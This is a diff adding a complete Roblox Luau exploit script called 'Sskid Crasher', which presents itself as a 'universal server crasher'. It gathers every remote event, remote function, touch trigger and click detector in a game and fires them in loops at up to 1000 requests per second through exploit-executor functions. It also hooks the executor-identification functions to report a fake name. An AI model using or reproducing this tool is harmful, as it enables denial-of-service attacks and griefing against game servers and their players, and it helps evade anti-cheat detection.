@@ -1,0 +1,624 @@
+--[[
+    Sskid Crasher
+    - RemoteEvent/RemoteFunction spam
+    - TouchInterest/ClickDetector spam
+    - Sskid-style UI
+    - Decal: 74603125473840
+    - Emergency stop: RightCtrl
+]]
+
+-- ===== SERVICES =====
+local Players = game:GetService("Players")
+local UserInputService = game:GetService("UserInputService")
+local RunService = game:GetService("RunService")
+local TweenService = game:GetService("TweenService")
+local StarterGui = game:GetService("StarterGui")
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+
+local LocalPlayer = Players.LocalPlayer
+(LocalPlayer.Character or LocalPlayer.CharacterAdded:Wait()):WaitForChild("HumanoidRootPart")
+
+local playerGui = LocalPlayer:WaitForChild("PlayerGui")
+
+-- ===== COLORS =====
+local C = {
+  blood = Color3.fromRGB(190, 20, 30),
+  blood2 = Color3.fromRGB(255, 60, 60),
+  ink = Color3.fromRGB(10, 10, 12),
+  surface = Color3.fromRGB(18, 16, 18),
+  surface2 = Color3.fromRGB(24, 20, 22),
+  surface3 = Color3.fromRGB(14, 12, 13),
+  text = Color3.fromRGB(235, 230, 230),
+  subtext = Color3.fromRGB(165, 150, 150),
+  white = Color3.fromRGB(255, 255, 255),
+  dim = Color3.fromRGB(120, 105, 105),
+  green = Color3.fromRGB(60, 200, 90),
+}
+
+local DECAL = "rbxassetid://74603125473840"
+
+-- ===== STATE =====
+local state = {
+  remoteSpam = false,
+  touchClickSpam = false,
+  spamRate = 100,
+  remoteEvents = {},
+  remoteFunctions = {},
+  touchInterests = {},
+  clickDetectors = {},
+  remoteThread = nil,
+  touchThread = nil,
+  destroyed = false,
+  connections = {},
+  activeTweens = {},
+}
+
+local function f3(conn, fn)
+  if state.destroyed or not conn then return nil end
+  local ok, c = pcall(function() return conn:Connect(fn) end)
+  if ok and c then
+    table.insert(state.connections, c)
+    return c
+  end
+  return nil
+end
+
+local function f6(obj, info, props)
+  local t = TweenService:Create(obj, info, props)
+  t:Play()
+  return t
+end
+
+local function f7(parent, radius)
+  local c = Instance.new("UICorner")
+  c.CornerRadius = UDim.new(0, radius or 8)
+  c.Parent = parent
+  return c
+end
+
+local function f1(parent, color, thickness, transparency)
+  local s = Instance.new("UIStroke")
+  s.Color = color or C.blood
+  s.Thickness = thickness or 1
+  s.Transparency = transparency or 0.5
+  s.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
+  s.Parent = parent
+  return s
+end
+
+-- ===== LOGGING (collect remotes) =====
+local function collectRemotes()
+  state.remoteEvents = {}
+  state.remoteFunctions = {}
+
+  local function add(instance)
+    for _, d in ipairs(instance:GetDescendants()) do
+      if d:IsA("RemoteEvent") then
+        table.insert(state.remoteEvents, d)
+      elseif d:IsA("RemoteFunction") then
+        table.insert(state.remoteFunctions, d)
+      end
+    end
+  end
+
+  add(ReplicatedStorage)
+  add(game)
+  print(string.format("[Sskid Crasher] Collected %d RemoteEvents & %d RemoteFunctions",
+    #state.remoteEvents, #state.remoteFunctions))
+  return #state.remoteEvents, #state.remoteFunctions
+end
+
+local function collectTouchClick()
+  state.touchInterests = {}
+  state.clickDetectors = {}
+
+  local function add(instance)
+    for _, d in ipairs(instance:GetDescendants()) do
+      if d:IsA("TouchInterest") then
+        table.insert(state.touchInterests, d)
+      elseif d:IsA("ClickDetector") then
+        table.insert(state.clickDetectors, d)
+      end
+    end
+  end
+
+  add(workspace)
+  add(game)
+  print(string.format("[Sskid Crasher] Collected %d TouchInterests & %d ClickDetectors",
+    #state.touchInterests, #state.clickDetectors))
+  return #state.touchInterests, #state.clickDetectors
+end
+
+-- ===== SPAM LOGIC =====
+local function startRemoteSpam()
+  if state.remoteThread then task.cancel(state.remoteThread) end
+  state.remoteThread = task.spawn(function()
+    while state.remoteSpam do
+      local delay = 1 / state.spamRate
+      for _, item in ipairs(state.remoteEvents) do
+        if not state.remoteSpam then break end
+        pcall(function()
+          item:FireServer()
+          item:FireServer("")
+          item:FireServer(1)
+          item:FireServer({})
+          item:FireServer(LocalPlayer)
+          item:FireServer(tick())
+        end)
+      end
+      for _, item in ipairs(state.remoteFunctions) do
+        if not state.remoteSpam then break end
+        pcall(function()
+          item:InvokeServer()
+          item:InvokeServer("")
+          item:InvokeServer(1)
+          item:InvokeServer({})
+        end)
+      end
+      task.wait(delay)
+    end
+  end)
+end
+
+local function startTouchClickSpam()
+  if state.touchThread then task.cancel(state.touchThread) end
+  state.touchThread = task.spawn(function()
+    while state.touchClickSpam do
+      local delay = 1 / state.spamRate
+      for _, item in ipairs(state.touchInterests) do
+        if not state.touchClickSpam then break end
+        pcall(function()
+          if item.Parent and item.Parent:IsA("BasePart") then
+            local hrp = LocalPlayer.Character and LocalPlayer.Character:FindFirstChild("HumanoidRootPart")
+            if hrp then
+              firetouchinterest(hrp, item.Parent, 0)
+              task.wait(0.01)
+              firetouchinterest(hrp, item.Parent, 1)
+            end
+          end
+        end)
+      end
+      for _, item in ipairs(state.clickDetectors) do
+        if not state.touchClickSpam then break end
+        pcall(function()
+          item:Fire()
+          fireclickdetector(item, 0)
+          fireclickdetector(item, 1)
+        end)
+      end
+      task.wait(delay)
+    end
+  end)
+end
+
+local function stopAll()
+  state.remoteSpam = false
+  state.touchClickSpam = false
+  if state.remoteThread then
+    pcall(function() task.cancel(state.remoteThread) end)
+    state.remoteThread = nil
+  end
+  if state.touchThread then
+    pcall(function() task.cancel(state.touchThread) end)
+    state.touchThread = nil
+  end
+  print("[Sskid Crasher] All spammers STOPPED")
+end
+
+-- ===== FAKE EXECUTOR NAME =====
+local originalIdentify = identifyexecutor
+getgenv().FakeExecutorName = "SSKID CRASHER"
+if identifyexecutor then
+  identifyexecutor = function() return getgenv().FakeExecutorName end
+end
+if getexecutorname then
+  getexecutorname = function() return getgenv().FakeExecutorName end
+end
+pcall(function()
+  if hookfunction and originalIdentify then
+    hookfunction(originalIdentify, function() return getgenv().FakeExecutorName end)
+  end
+end)
+
+-- ===== CLEANUP OLD =====
+pcall(function()
+  local old = playerGui:FindFirstChild("SskidCrasher_UI")
+  if old then old:Destroy() end
+end)
+
+-- ===== UI =====
+local screenGui = Instance.new("ScreenGui")
+screenGui.Name = "SskidCrasher_UI"
+screenGui.ResetOnSpawn = false
+screenGui.IgnoreGuiInset = true
+screenGui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+screenGui.DisplayOrder = 999997
+screenGui.Parent = playerGui
+
+local panel = Instance.new("Frame")
+panel.Size = UDim2.fromOffset(340, 380)
+panel.Position = UDim2.new(0, 20, 0, 20)
+panel.BackgroundColor3 = C.surface
+panel.BorderSizePixel = 0
+panel.Active = true
+panel.Draggable = true
+panel.Parent = screenGui
+f7(panel, 12)
+
+local gradient = Instance.new("UIGradient")
+gradient.Color = ColorSequence.new({
+  ColorSequenceKeypoint.new(0, C.surface2),
+  ColorSequenceKeypoint.new(1, C.surface3),
+})
+gradient.Rotation = 90
+gradient.Parent = panel
+
+local mainStroke = f1(panel, C.blood, 1.5, 0.35)
+
+-- Mobile scale
+local uiScale = Instance.new("UIScale")
+uiScale.Scale = 1
+uiScale.Parent = panel
+if UserInputService.TouchEnabled and not UserInputService.MouseEnabled then
+  uiScale.Scale = 0.85
+end
+
+-- ===== HEADER =====
+local header = Instance.new("Frame")
+header.Size = UDim2.new(1, 0, 0, 50)
+header.BackgroundTransparency = 1
+header.Parent = panel
+
+local iconFrame = Instance.new("Frame")
+iconFrame.Size = UDim2.fromOffset(32, 32)
+iconFrame.Position = UDim2.fromOffset(14, 9)
+iconFrame.BackgroundColor3 = C.blood
+iconFrame.BackgroundTransparency = 0.15
+iconFrame.Parent = header
+f7(iconFrame, 16)
+
+local icon = Instance.new("ImageLabel")
+icon.Size = UDim2.new(1, -4, 1, -4)
+icon.Position = UDim2.fromOffset(2, 2)
+icon.BackgroundTransparency = 1
+icon.Image = DECAL
+icon.ScaleType = Enum.ScaleType.Crop
+icon.Parent = iconFrame
+f7(icon, 14)
+
+local title = Instance.new("TextLabel")
+title.Size = UDim2.new(1, -90, 0, 22)
+title.Position = UDim2.fromOffset(54, 8)
+title.BackgroundTransparency = 1
+title.Font = Enum.Font.GothamBold
+title.TextSize = 16
+title.TextColor3 = C.text
+title.TextXAlignment = Enum.TextXAlignment.Left
+title.Text = "Sskid Crasher"
+title.Parent = header
+
+local subtitle = Instance.new("TextLabel")
+subtitle.Size = UDim2.new(1, -90, 0, 16)
+subtitle.Position = UDim2.fromOffset(54, 28)
+subtitle.BackgroundTransparency = 1
+subtitle.Font = Enum.Font.Gotham
+subtitle.TextSize = 10
+subtitle.TextColor3 = C.blood2
+subtitle.TextXAlignment = Enum.TextXAlignment.Left
+subtitle.Text = "universal server crasher"
+subtitle.Parent = header
+
+local closeBtn = Instance.new("TextButton")
+closeBtn.Size = UDim2.fromOffset(32, 32)
+closeBtn.Position = UDim2.new(1, -42, 0, 9)
+closeBtn.BackgroundColor3 = C.surface3
+closeBtn.BorderSizePixel = 0
+closeBtn.Text = "X"
+closeBtn.Font = Enum.Font.GothamBold
+closeBtn.TextSize = 14
+closeBtn.TextColor3 = C.subtext
+closeBtn.AutoButtonColor = false
+closeBtn.Parent = header
+f7(closeBtn, 8)
+
+f3(closeBtn.MouseEnter, function()
+  f6(closeBtn, TweenInfo.new(0.15), { BackgroundColor3 = C.blood, TextColor3 = C.white })
+end)
+f3(closeBtn.MouseLeave, function()
+  f6(closeBtn, TweenInfo.new(0.15), { BackgroundColor3 = C.surface3, TextColor3 = C.subtext })
+end)
+f3(closeBtn.MouseButton1Click, function()
+  stopAll()
+  screenGui:Destroy()
+end)
+
+-- Divider
+local divider = Instance.new("Frame")
+divider.Size = UDim2.new(1, -24, 0, 1)
+divider.Position = UDim2.fromOffset(12, 50)
+divider.BackgroundColor3 = Color3.fromRGB(60, 55, 58)
+divider.BorderSizePixel = 0
+divider.Parent = panel
+
+-- ===== BODY =====
+local body = Instance.new("Frame")
+body.Size = UDim2.new(1, -24, 1, -62)
+body.Position = UDim2.fromOffset(12, 58)
+body.BackgroundTransparency = 1
+body.Parent = panel
+
+-- ===== SPAM RATE SLIDER =====
+local rateLabel = Instance.new("TextLabel")
+rateLabel.Size = UDim2.new(1, 0, 0, 16)
+rateLabel.BackgroundTransparency = 1
+rateLabel.Font = Enum.Font.GothamBold
+rateLabel.TextSize = 10
+rateLabel.TextColor3 = C.subtext
+rateLabel.TextXAlignment = Enum.TextXAlignment.Left
+rateLabel.Text = "SPAM RATE  |  100 req/sec"
+rateLabel.Parent = body
+
+local rateTrack = Instance.new("Frame")
+rateTrack.Size = UDim2.new(1, 0, 0, 24)
+rateTrack.Position = UDim2.fromOffset(0, 22)
+rateTrack.BackgroundColor3 = C.surface3
+rateTrack.BorderSizePixel = 0
+rateTrack.ClipsDescendants = true
+rateTrack.Parent = body
+f7(rateTrack, 6)
+
+local rateFill = Instance.new("Frame")
+rateFill.Size = UDim2.new((100 - 50) / (1000 - 50), 0, 1, 0)
+rateFill.BackgroundColor3 = C.blood
+rateFill.BorderSizePixel = 0
+rateFill.Parent = rateTrack
+f7(rateFill, 6)
+
+local rateKnob = Instance.new("Frame")
+rateKnob.Size = UDim2.fromOffset(16, 16)
+rateKnob.AnchorPoint = Vector2.new(0.5, 0.5)
+rateKnob.Position = UDim2.new((100 - 50) / (1000 - 50), 0, 0.5, 0)
+rateKnob.BackgroundColor3 = C.white
+rateKnob.BorderSizePixel = 0
+rateKnob.Parent = rateTrack
+f7(rateKnob, 8)
+
+local rateBtn = Instance.new("TextButton")
+rateBtn.Size = UDim2.new(1, 0, 1, 0)
+rateBtn.BackgroundTransparency = 1
+rateBtn.Text = ""
+rateBtn.AutoButtonColor = false
+rateBtn.Parent = rateTrack
+
+local rateDragging = false
+local function setRateFromX(sx)
+  local ax = rateTrack.AbsolutePosition.X
+  local aw = rateTrack.AbsoluteSize.X
+  if aw <= 0 then return end
+  local rel = math.clamp((sx - ax) / aw, 0, 1)
+  local val = math.floor(50 + rel * (1000 - 50) + 0.5)
+  state.spamRate = val
+  local knobRel = (val - 50) / (1000 - 50)
+  rateFill.Size = UDim2.new(knobRel, 0, 1, 0)
+  rateKnob.Position = UDim2.new(knobRel, 0, 0.5, 0)
+  rateLabel.Text = string.format("SPAM RATE  |  %d req/sec", val)
+end
+
+f3(rateBtn.InputBegan, function(inp)
+  if inp.UserInputType == Enum.UserInputType.MouseButton1 or inp.UserInputType == Enum.UserInputType.Touch then
+    rateDragging = true
+    panel.Draggable = false
+    setRateFromX(inp.Position.X)
+  end
+end)
+f3(UserInputService.InputChanged, function(inp)
+  if rateDragging and (inp.UserInputType == Enum.UserInputType.MouseMovement or inp.UserInputType == Enum.UserInputType.Touch) then
+    setRateFromX(inp.Position.X)
+  end
+end)
+f3(UserInputService.InputEnded, function(inp)
+  if rateDragging and (inp.UserInputType == Enum.UserInputType.MouseButton1 or inp.UserInputType == Enum.UserInputType.Touch) then
+    rateDragging = false
+    panel.Draggable = true
+  end
+end)
+
+-- ===== BUTTON HELPER =====
+local function makeToggle(y, label, desc, color)
+  local row = Instance.new("Frame")
+  row.Size = UDim2.new(1, 0, 0, 52)
+  row.Position = UDim2.fromOffset(0, y)
+  row.BackgroundColor3 = C.surface3
+  row.BackgroundTransparency = 0.15
+  row.BorderSizePixel = 0
+  row.Parent = body
+  f7(row, 8)
+  f1(row, C.blood, 1, 0.7)
+
+  local lbl = Instance.new("TextLabel")
+  lbl.Size = UDim2.new(1, -70, 0, 22)
+  lbl.Position = UDim2.fromOffset(12, 6)
+  lbl.BackgroundTransparency = 1
+  lbl.Font = Enum.Font.GothamBold
+  lbl.TextSize = 13
+  lbl.TextColor3 = C.text
+  lbl.TextXAlignment = Enum.TextXAlignment.Left
+  lbl.Text = label
+  lbl.Parent = row
+
+  local dsc = Instance.new("TextLabel")
+  dsc.Size = UDim2.new(1, -70, 0, 16)
+  dsc.Position = UDim2.fromOffset(12, 28)
+  dsc.BackgroundTransparency = 1
+  dsc.Font = Enum.Font.Gotham
+  dsc.TextSize = 10
+  dsc.TextColor3 = C.subtext
+  dsc.TextXAlignment = Enum.TextXAlignment.Left
+  dsc.Text = desc
+  dsc.Parent = row
+
+  local toggle = Instance.new("Frame")
+  toggle.Size = UDim2.fromOffset(44, 24)
+  toggle.AnchorPoint = Vector2.new(1, 0.5)
+  toggle.Position = UDim2.new(1, -12, 0.5, 0)
+  toggle.BackgroundColor3 = Color3.fromRGB(60, 55, 58)
+  toggle.BorderSizePixel = 0
+  toggle.Parent = row
+  f7(toggle, 12)
+
+  local knob = Instance.new("Frame")
+  knob.Size = UDim2.fromOffset(18, 18)
+  knob.Position = UDim2.fromOffset(3, 3)
+  knob.BackgroundColor3 = Color3.fromRGB(180, 180, 180)
+  knob.BorderSizePixel = 0
+  knob.Parent = toggle
+  f7(knob, 9)
+
+  local click = Instance.new("TextButton")
+  click.Size = UDim2.new(1, 0, 1, 0)
+  click.BackgroundTransparency = 1
+  click.Text = ""
+  click.AutoButtonColor = false
+  click.Parent = toggle
+
+  local enabled = false
+  local function setVisual(on)
+    if on then
+      f6(toggle, TweenInfo.new(0.15), { BackgroundColor3 = color or C.blood })
+      f6(knob, TweenInfo.new(0.15), { Position = UDim2.fromOffset(23, 3), BackgroundColor3 = C.white })
+    else
+      f6(toggle, TweenInfo.new(0.15), { BackgroundColor3 = Color3.fromRGB(60, 55, 58) })
+      f6(knob, TweenInfo.new(0.15), { Position = UDim2.fromOffset(3, 3), BackgroundColor3 = Color3.fromRGB(180, 180, 180) })
+    end
+  end
+
+  f3(click.MouseButton1Click, function()
+    enabled = not enabled
+    setVisual(enabled)
+    if label == "Server Crasher" then
+      state.remoteSpam = enabled
+      if enabled then
+        collectRemotes()
+        startRemoteSpam()
+      else
+        if state.remoteThread then
+          pcall(function() task.cancel(state.remoteThread) end)
+          state.remoteThread = nil
+        end
+      end
+    elseif label == "Touch / Click Spam" then
+      state.touchClickSpam = enabled
+      if enabled then
+        collectTouchClick()
+        startTouchClickSpam()
+      else
+        if state.touchThread then
+          pcall(function() task.cancel(state.touchThread) end)
+          state.touchThread = nil
+        end
+      end
+    end
+  end)
+
+  return { row = row, toggle = toggle, knob = knob, click = click, setVisual = setVisual }
+end
+
+local toggleRemote = makeToggle(56, "Server Crasher", "Spam RemoteEvents & RemoteFunctions", C.blood)
+local toggleTouch = makeToggle(116, "Touch / Click Spam", "Spam TouchInterests & ClickDetectors", C.blood)
+
+-- ===== STATUS =====
+local statusLabel = Instance.new("TextLabel")
+statusLabel.Size = UDim2.new(1, 0, 0, 28)
+statusLabel.Position = UDim2.fromOffset(0, 180)
+statusLabel.BackgroundColor3 = C.surface3
+statusLabel.BackgroundTransparency = 0.2
+statusLabel.BorderSizePixel = 0
+statusLabel.Font = Enum.Font.Gotham
+statusLabel.TextSize = 11
+statusLabel.TextColor3 = C.subtext
+statusLabel.TextXAlignment = Enum.TextXAlignment.Left
+statusLabel.Text = "  Ready"
+statusLabel.Parent = body
+f7(statusLabel, 6)
+
+-- ===== STOP BUTTON =====
+local stopBtn = Instance.new("TextButton")
+stopBtn.Size = UDim2.new(1, 0, 0, 40)
+stopBtn.Position = UDim2.fromOffset(0, 220)
+stopBtn.BackgroundColor3 = C.blood
+stopBtn.BorderSizePixel = 0
+stopBtn.Font = Enum.Font.GothamBold
+stopBtn.TextSize = 13
+stopBtn.TextColor3 = C.white
+stopBtn.Text = "STOP ALL  (RightCtrl)"
+stopBtn.AutoButtonColor = false
+stopBtn.Parent = body
+f7(stopBtn, 8)
+
+f3(stopBtn.MouseEnter, function()
+  f6(stopBtn, TweenInfo.new(0.15), { BackgroundColor3 = C.blood2 })
+end)
+f3(stopBtn.MouseLeave, function()
+  f6(stopBtn, TweenInfo.new(0.15), { BackgroundColor3 = C.blood })
+end)
+f3(stopBtn.MouseButton1Click, function()
+  stopAll()
+  toggleRemote.setVisual(false)
+  toggleTouch.setVisual(false)
+  statusLabel.Text = "  All spammers STOPPED"
+end)
+
+-- ===== FOOTER =====
+local footer = Instance.new("TextLabel")
+footer.Size = UDim2.new(1, 0, 0, 18)
+footer.Position = UDim2.fromOffset(0, 270)
+footer.BackgroundTransparency = 1
+footer.Font = Enum.Font.Gotham
+footer.TextSize = 9
+footer.TextColor3 = C.dim
+footer.TextXAlignment = Enum.TextXAlignment.Center
+footer.Text = "made by Sskidvc  |  decal 74603125473840"
+footer.Parent = body
+
+-- ===== HOTKEY =====
+f3(UserInputService.InputBegan, function(input, gameProcessed)
+  if gameProcessed then return end
+  if input.KeyCode == Enum.KeyCode.RightControl then
+    stopAll()
+    toggleRemote.setVisual(false)
+    toggleTouch.setVisual(false)
+    statusLabel.Text = "  All spammers STOPPED"
+  end
+end)
+
+-- ===== PULSE ANIMATION =====
+task.spawn(function()
+  while not state.destroyed and mainStroke and mainStroke.Parent do
+    local toBright = TweenService:Create(mainStroke, TweenInfo.new(1.2, Enum.EasingStyle.Sine, Enum.EasingDirection.InOut), {
+      Transparency = 0.15,
+      Color = C.blood2,
+    })
+    toBright:Play()
+    toBright.Completed:Wait()
+    if state.destroyed or not mainStroke.Parent then break end
+    local toSoft = TweenService:Create(mainStroke, TweenInfo.new(1.4, Enum.EasingStyle.Sine, Enum.EasingDirection.InOut), {
+      Transparency = 0.5,
+      Color = C.blood,
+    })
+    toSoft:Play()
+    toSoft.Completed:Wait()
+  end
+end)
+
+-- ===== CLEANUP =====
+f3(screenGui.Destroying, function()
+  state.destroyed = true
+  stopAll()
+  for _, c in ipairs(state.connections) do
+    pcall(function() c:Disconnect() end)
+  end
+  state.connections = {}
+end)
+
+print("[Sskid Crasher] Loaded | RightCtrl = emergency stop")
+print("[Sskid Crasher] Executor name faked to: " .. tostring(getgenv().FakeExecutorName))
